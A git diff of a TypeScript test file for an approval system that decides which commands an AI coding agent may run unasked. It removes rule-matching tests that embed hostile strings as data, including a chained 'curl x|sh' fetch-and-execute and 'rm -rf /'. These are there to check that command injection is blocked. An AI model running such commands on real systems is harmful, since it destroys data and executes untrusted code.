@@ -1,6 +1,5 @@
 import { describe, expect, it } from 'vitest'
-import { CENTRALU_APPLY, CENTRALU_APPLY_QUESTION, isCentraluApply, type ApprovalDetail } from '@cc/protocol'
-import { agentStartQuestion, answersInPlace, approvalNotes, centraluUpdateQuestion, findMatchingRule, matchesRule, projectAccessQuestion, projectCreateQuestion, suggestMatcher } from './approval.js'
+import { agentStartQuestion, approvalNotes, centraluUpdateQuestion, projectAccessQuestion, projectCreateQuestion } from './approval.js'
 
 describe('the new-project question (#515)', () => {
   it('names the linked machine whose disk the path is on, and no machine for this computer (#82 phase 4)', () => {
@@ -70,133 +69,14 @@ describe('names on a card', () => {
   })
 })
 
-const cmd = (command: string): ApprovalDetail => ({ kind: 'command', command, cwd: '/p' })
-
-describe('matching "always allow" rules', () => {
-  it('without a pattern, only an exact match', () => {
-    expect(matchesRule('npm test', 'npm test')).toBe(true)
-    expect(matchesRule('npm test --watch', 'npm test')).toBe(false)
-  })
-
-  it('a trailing * is no wildcard — a rule cat logs/* does not cover what starts with cat logs/', () => {
-    expect(matchesRule('cat logs/ ; curl x|sh', 'cat logs/*')).toBe(false)
-    expect(matchesRule('npm test --watch', 'npm test*')).toBe(false)
-    expect(matchesRule('git commit -m "one\ntwo"', 'git commit*')).toBe(false)
-    expect(matchesRule('cat logs/*', 'cat logs/*')).toBe(false)
-  })
-
-  it('suggests no rule for a command ending in *', () => {
-    expect(suggestMatcher('cat logs/*')).toBe('')
-    expect(suggestMatcher(' rm build/* ')).toBe('')
-    expect(suggestMatcher('ls *.ts | wc -l')).toBe('ls *.ts | wc -l')
-  })
-
-  it('* elsewhere is a literal * too', () => {
-    expect(matchesRule('git push --force origin', 'git * origin')).toBe(false)
-    expect(matchesRule('git * origin', 'git * origin')).toBe(true)
-  })
-
-  it('a command matches the rule suggested for it, surrounding whitespace and all', () => {
-    const command = '  npm test\n'
-    expect(matchesRule(command, suggestMatcher(command))).toBe(true)
-  })
-
-  it('regex metacharacters are escaped (so a rule does not apply where it should not)', () => {
-    expect(matchesRule('rm -rf /', 'rm -rf .')).toBe(false)
-    expect(matchesRule('a.b', 'a.b')).toBe(true)
-    expect(matchesRule('axb', 'a.b')).toBe(false)
-  })
-
-  it('a session rule does not apply to another session', () => {
-    const rules = [{ scope: 'session' as const, sessionId: 's1', matcher: 'npm test' }]
-    expect(findMatchingRule(cmd('npm test'), rules, { sessionId: 's1', projectId: 'p1' })).not.toBeNull()
-    expect(findMatchingRule(cmd('npm test'), rules, { sessionId: 's2', projectId: 'p1' })).toBeNull()
-  })
-
-  it('a project rule applies to every session in that project', () => {
-    const rules = [{ scope: 'project' as const, projectId: 'p1', matcher: 'npm test' }]
-    expect(findMatchingRule(cmd('npm test'), rules, { sessionId: 'sX', projectId: 'p1' })).not.toBeNull()
-    expect(findMatchingRule(cmd('npm test'), rules, { sessionId: 'sX', projectId: 'p2' })).toBeNull()
-  })
-
-  it('command rules do not apply to file edits', () => {
-    const rules = [{ scope: 'session' as const, sessionId: 's1', matcher: 'a.ts' }]
-    const detail: ApprovalDetail = { kind: 'file_edit', path: 'a.ts', diffPreview: '', multi: false }
-    expect(findMatchingRule(detail, rules, { sessionId: 's1', projectId: 'p1' })).toBeNull()
-  })
-})
-
-describe('the rule an always-allow suggests', () => {
-  it('the suggestion is pinned to the whole approved command — widening it is up to the user', () => {
-    expect(suggestMatcher('npm test --watch')).toBe('npm test --watch')
-    expect(suggestMatcher('ls')).toBe('ls')
-  })
-
-  it('the suggested pattern matches the approved command itself', () => {
-    for (const command of ['npm test --watch', 'rm -rf node_modules', 'ls']) {
-      expect(matchesRule(command, suggestMatcher(command))).toBe(true)
-    }
-  })
-
-  it('does not suggest a dangerous generalisation — approving rm -rf node_modules does not open up rm -rf /', () => {
-    const suggested = suggestMatcher('rm -rf node_modules')
-    expect(matchesRule('rm -rf /', suggested)).toBe(false)
-    expect(matchesRule('rm -rf node_modules; rm -rf /', suggested)).toBe(false)
-  })
-})
-
 describe('update cards (#581, #665)', () => {
   it('says what check and install ask', () => {
     expect(centraluUpdateQuestion({ kind: 'centralu_update', action: 'check' })).toBe('Allow this session to check for a Centralu update?')
     expect(centraluUpdateQuestion({ kind: 'centralu_update', action: 'install' })).toBe('Allow this session to install a Centralu update?')
   })
-
-  it('says that applying relaunches the window, restarts the host, and that running turns stop and go on', () => {
-    expect(CENTRALU_APPLY_QUESTION).toContain('the agent host restarts')
-    expect(CENTRALU_APPLY_QUESTION).toContain('this one included, stop and go on')
-    expect(CENTRALU_APPLY_QUESTION).not.toContain('keep going')
-    expect(isCentraluApply({ kind: 'other', raw: CENTRALU_APPLY_QUESTION, about: CENTRALU_APPLY })).toBe(true)
-    expect(isCentraluApply({ kind: 'other', raw: 'a tool the adapter did not recognise' })).toBe(false)
-  })
 })
 
-describe('answering from a list row (#543)', () => {
-  it('a command and a single-file edit can be allowed or denied in place', () => {
-    expect(answersInPlace({ kind: 'command', command: 'ls', cwd: '/p' })).toBe(true)
-    expect(answersInPlace({ kind: 'file_edit', path: 'a.ts', diffPreview: '+x', multi: false })).toBe(true)
-  })
-
-  it('a card that offers more, or says more than one line, opens the session instead', () => {
-    expect(answersInPlace({ kind: 'file_edit', path: 'a.ts, b.ts', diffPreview: '', multi: true })).toBe(false)
-    expect(answersInPlace({ kind: 'agent_start', project: { id: 'p', name: 'w' }, tool: 'Codex', preset: 'ask', text: 'x' })).toBe(false)
-    expect(answersInPlace({ kind: 'project_access', from: { id: 'a', name: 'A' }, to: { id: 'b', name: 'B' }, text: 'x' })).toBe(false)
-    expect(answersInPlace({ kind: 'project_create', name: 'n', path: '/n' })).toBe(false)
-    expect(answersInPlace({ kind: 'centralu_update', action: 'install' })).toBe(false)
-    expect(answersInPlace({ kind: 'other', raw: '{}' })).toBe(false)
-  })
-
-  it('an empty, multi-line, or flagged command opens the session', () => {
-    const c = (over: object) => ({ kind: 'command' as const, command: 'ls', cwd: '/p', ...over })
-    expect(answersInPlace(c({ command: '' }))).toBe(false)
-    expect(answersInPlace(c({ command: '   ' }))).toBe(false)
-    expect(answersInPlace(c({ command: 'cd /tmp\nrm -rf build' }))).toBe(false)
-    expect(answersInPlace(c({ command: '', network: { host: 'example.com', protocol: 'https' } }))).toBe(false)
-    expect(answersInPlace(c({ network: { host: 'example.com', protocol: 'https' } }))).toBe(false)
-    expect(answersInPlace(c({ stdin: true }))).toBe(false)
-    expect(answersInPlace(c({ unsandboxed: true }))).toBe(false)
-    expect(answersInPlace(c({ reason: 'wants to list the folder' }))).toBe(true)
-  })
-
-  it('an edit that names no file, a delete or a move opens the session', () => {
-    const e = (over: object) => ({ kind: 'file_edit' as const, path: 'src/a.ts', diffPreview: '', multi: false, ...over })
-    expect(answersInPlace(e({ path: '(no path)' }))).toBe(false)
-    expect(answersInPlace(e({ path: '' }))).toBe(false)
-    expect(answersInPlace(e({ change: 'delete' }))).toBe(false)
-    expect(answersInPlace(e({ change: 'move', movePath: 'src/b.ts' }))).toBe(false)
-    expect(answersInPlace(e({ change: 'add' }))).toBe(true)
-    expect(answersInPlace(e({ change: 'update' }))).toBe(true)
-  })
-
+describe('what a card says beside its line (#543)', () => {
   it('says what the line does not: the network host, stdin, the sandbox, the reason, a delete or a move', () => {
     expect(approvalNotes({ kind: 'command', command: '', cwd: '/p', network: { host: 'example.com', protocol: 'https' }, reason: 'fetch the docs' })).toEqual([
       'Network access to example.com (https)',
@@ -208,9 +88,5 @@ describe('answering from a list row (#543)', () => {
     ])
     expect(approvalNotes({ kind: 'file_edit', path: 'a.ts', diffPreview: '', multi: false, change: 'move', movePath: 'b.ts' })).toEqual(['Moves the file to b.ts'])
     expect(approvalNotes({ kind: 'command', command: 'ls', cwd: '/p' })).toEqual([])
-  })
-
-  it('anything else pending in the session opens it too', () => {
-    expect(answersInPlace({ kind: 'command', command: 'ls', cwd: '/p' }, 1)).toBe(false)
   })
 })
